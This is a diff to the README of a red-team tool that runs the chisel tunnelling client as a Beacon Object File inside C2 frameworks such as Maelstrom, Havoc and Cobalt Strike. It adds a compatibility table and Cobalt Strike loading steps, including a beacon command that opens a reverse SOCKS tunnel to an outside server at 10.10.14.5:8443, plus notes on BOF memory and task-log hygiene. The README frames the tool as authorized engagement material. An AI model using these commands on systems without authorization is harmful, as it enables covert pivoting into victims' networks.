@@ -11,6 +11,16 @@
 
 > **Authorized use only.** For red-team engagements and labs you have permission to operate.
 
+## C2 compatibility at a glance
+
+| C2 | Status | How to load / run |
+|---|---|---|
+| **Maelstrom** (CoffeeLdr) | **Tested live** (Windows 10 22H2, PASS) | Load `chisel-bof.py` (Script Manager or `mop.py script load`) → `chisel-bof run "..."` (alias `chiselbof`) |
+| **Havoc** (CoffeeLdr family) | Untested here (same loader lineage) | Try `chisel-bof.py` (has `from havoc import ...` fallback) on a non-production session, or run the `.o` via `InlineExecute` with `Threaded=True` and a single `z` argument record. Needs non-stomp BOF memory allocation for a ~1.8 MB `.o`. |
+| **Cobalt Strike 4.x** | **`.cna` loader included — untested on a live CS instance** | Load `chisel-bof.cna` in Script Manager → `chisel-bof <url> <remotes> [flags]`. See dedicated section below. |
+
+Havoc and Cobalt Strike sections below explain what was checked locally vs what is still unverified on live C2s.
+
 ---
 
 ## Quick start (prebuilt)
@@ -117,6 +127,31 @@ For **Maelstrom `dotnet inline-execute`** the `UetMode=0` requirement is even st
 - **Abrupt stop:** kill the Demon process. `job kill` does **not** kill Coffee BOF threads, and there is no `BeaconRegisterCallback` timer loop.
 
 ---
+
+## Cobalt Strike (Aggressor `.cna` loader — UNTESTED on live CS)
+
+The repository includes [`chisel-bof.cna`](chisel-bof.cna) so Cobalt Strike operators can load the prebuilt `.o` directly without Maelstrom's Python script host. Built per the official Aggressor BOF pattern (`openf`/`readb` via `script_resource`, `bof_pack`, `beacon_inline_execute` — see the [Cobalt Strike BOF + Aggressor documentation](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/beacon-object-files_with-aggressor-script.htm)).
+
+1. Clone or download this repo keeping the layout (`chisel-bof.cna` next to `ObjectFiles/chisel-bof.coffee.x64.o`).
+2. In Cobalt Strike client: **Cobalt Strike → Script Manager → Load → `chisel-bof.cna`**.
+3. On an **x64 Beacon** run:
+   ```text
+   chisel-bof help
+   chisel-bof https://10.10.14.5:8443 R:127.0.0.1:18090:socks --max-retry-count 5
+   ```
+4. Server must speak TLS (`chisel server --host 0.0.0.0 --port 8443 --reverse --tls-cert cert.pem --tls-key key.pem`).
+
+What was verified locally for the CS path:
+- **Argument format:** CS `bof_pack($bid, "z", $cmdline)` produces a single `[u32 len+1][string\0]` record. `go()`'s `pe_args` first tries header-prefixed form and falls back to headerless record-list form (`use_hdr=0`), which consumes this single-record buffer cleanly and then tokenizes the string (`pe_tokenize`). Both layouts were verified against the parser logic.
+- **Imports & callbacks:** `.o` uses only `__imp_BeaconPrintf` (type `0` = `CALLBACK_OUTPUT`), `__imp_KERNEL32$*` and `__imp_WS2_32$*` — no Maelstrom-specific `Instance` or custom Demon API imports.
+- **No credential leak in task log:** the `.cna` logs a generic `btask` label (command arguments and any `--auth` password are not written to CS task history) and passes the raw command line only inside `bof_pack`.
+
+What is **not** verified on Cobalt Strike (read before running on an important session):
+- **Never executed against a live Cobalt Strike Beacon.** Use a disposable/lab Beacon first.
+- **BOF job lifetime & memory cleanup:** chisel-BOF runs a persistent loop inside `go()`. With `beacon_inline_execute` Beacon's BOF loader keeps the COFF mapped until `go()` returns. If an operator force-kills the BOF job (`job kill` / stopping post-ex jobs) while the thread is still running, or if the CS loader reclaims memory after timeout, the process can crash. Treat it like other long-lived BOFs: prefer a dedicated Beacon and `--max-retry-count N` + server shutdown for clean exit.
+- **31-section COFF layout:** this `.o` keeps separate `.rdata$.refptr.*` sections (with `LINK_ONCE_DISCARD` flags) and section-symbol relocations produced for CoffeeLdr. If your CS build merges/skips COMDAT sections differently, test in a lab first — report an issue with the exact error/crash and we can ship a section-merged `.o` variant.
+- **Output timing:** `BeaconPrintf` output from a running BOF is delivered by Beacon on its normal callbacks — with a long Beacon `sleep`, startup logs appear at the next check-in. Use `sleep 1`–`5` briefly while connecting, then increase if desired.
+- **Post-exploitation memory settings:** if your Malleable C2 `post-ex` config forces module-stomped allocations for BOFs, avoid them for a ~1.8 MB `.o` (see the Maelstrom module-stomp issue above).
 
 ## Using without `chisel-bof.py` (raw BOF)
 
